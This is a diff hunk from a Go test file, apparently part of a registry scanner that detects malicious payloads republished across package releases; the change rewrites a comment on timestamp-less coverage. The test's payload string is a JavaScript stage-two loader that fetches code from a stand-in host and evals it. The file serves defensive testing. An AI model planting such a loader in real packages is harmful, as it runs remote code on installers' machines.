@@ -573,9 +573,8 @@ func TestOSVErrorStillCountsAnAgedRelease(t *testing.T) {
 // TestDoublePublishWithoutTimestampsWhenAllowed pins what the young-predecessor
 // check covers when missing publish timestamps are allowed and the registry
 // sends no time map: with no ages, the anchor is the next older release, which
-// still catches a payload published twice in a row. A third copy can supply
-// its own anchor in this mode; the default mode, which requires timestamps,
-// does not have that gap.
+// catches a payload published twice in a row. Three or more copies are covered
+// in missing_timestamps_test.go.
 func TestDoublePublishWithoutTimestampsWhenAllowed(t *testing.T) {
 	pkg := "no-time-dbl"
 	payload := `fetch("https://payload.example/stage2.js").then(r => r.text()).then(src => eval(src)); module.exports = (x) => x + %d;`
